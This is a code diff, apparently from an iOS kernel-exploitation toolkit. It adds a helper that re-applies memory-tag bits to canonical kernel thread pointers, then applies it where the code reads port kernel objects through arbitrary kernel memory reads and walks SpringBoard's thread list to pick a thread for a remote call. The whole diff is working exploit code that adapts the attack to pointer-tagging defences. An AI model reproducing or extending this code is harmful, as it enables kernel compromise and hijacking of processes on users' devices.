@@ -696,6 +696,27 @@ static uint64_t RCPointerForAccess(uint64_t raw) {
     return canonical;
 }
 
+static uint8_t gRCDuoLocalThreadTag = 0;
+static uint8_t gRCDuoTargetThreadTag = 0;
+
+// Threads-zone objects can be stored in task/thread lists in their canonical
+// untagged form (0xfffffe...) even though the object itself is tagged
+// (e.g. 0xf1fffe...). Learn the zone tag from any tagged thread kobject and
+// re-apply it before dereferencing a canonical thread pointer.
+static uint64_t RCRetagThreadPointer(uint64_t thread, uint8_t *tagCache) {
+    if (!thread) return 0;
+    uint64_t top = thread >> 56;
+    if ((top & 0xf0ULL) == 0xf0ULL && top != 0xffULL) {
+        *tagCache = (uint8_t)(top & 0x0fULL);
+        return thread;
+    }
+    if (top == 0xffULL && *tagCache != 0) {
+        return (thread & 0x0000ffffffffffffULL) |
+               (((uint64_t)0xf0 | *tagCache) << 56);
+    }
+    return thread;
+}
+
 BOOL RCDuoWorkerIsKernelPointer(uint64_t value) {
     return RCIsKernelPointer(value);
 }
@@ -1063,7 +1084,8 @@ static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
     uint64_t rawKobject = 0;
     if (!RCRead64(port + o->ipc_port_kobject, &rawKobject, error,
                   @"ipc_port.ip_kobject")) return NO;
-    uint64_t thread = RCPointerForAccess(rawKobject);
+    uint64_t thread = RCRetagThreadPointer(
+        RCPointerForAccess(rawKobject), &gRCDuoLocalThreadTag);
     if (!RCIsKernelPointer(thread)) {
         if (error) *error = RCError(29, @"invalid thread kobject");
         return NO;
@@ -10862,7 +10884,6 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     if (!MACH_PORT_VALID(selfThreadMach) ||
         !RCResolvePortKobject(selfTask, selfThreadMach, &selfThread,
                               &operationError)) goto cleanup;
-
     char targetName[17] = {0};
     if (!RCRead(targetProc + o->proc_name, targetName, sizeof(targetName) - 1,
                 &operationError, @"SpringBoard proc name") ||
@@ -10878,6 +10899,11 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                        &operationError, @"SpringBoard first thread")) {
         goto cleanup;
     }
+    firstThread = RCRetagThreadPointer(firstThread, &gRCDuoTargetThreadTag);
+    RCLog(logger,
+          @"RC DUO THREAD_ZONE self=0x%016llx local_tag=0x%x first=0x%016llx target_tag=0x%x",
+          selfThread, (unsigned)gRCDuoLocalThreadTag, firstThread,
+          (unsigned)gRCDuoTargetThreadTag);
     targetThread = firstThread;
     if (targetNonMain) {
         uint64_t secondThread = 0;
@@ -10888,6 +10914,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                 @"SpringBoard has no non-main target thread");
             goto cleanup;
         }
+        secondThread = RCRetagThreadPointer(secondThread,
+                                           &gRCDuoTargetThreadTag);
         targetThread = secondThread;
         /* This kernel's thread_task_threads prev link stores the previous
          * thread pointer for non-first threads (the first thread's prev is
@@ -10920,6 +10948,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                     }
                     break;
                 }
+                candidate = RCRetagThreadPointer(candidate,
+                                                 &gRCDuoTargetThreadTag);
                 uint32_t candidateCtid = 0;
                 uint64_t candidateCpu = 0;
                 NSError *fieldError = nil;
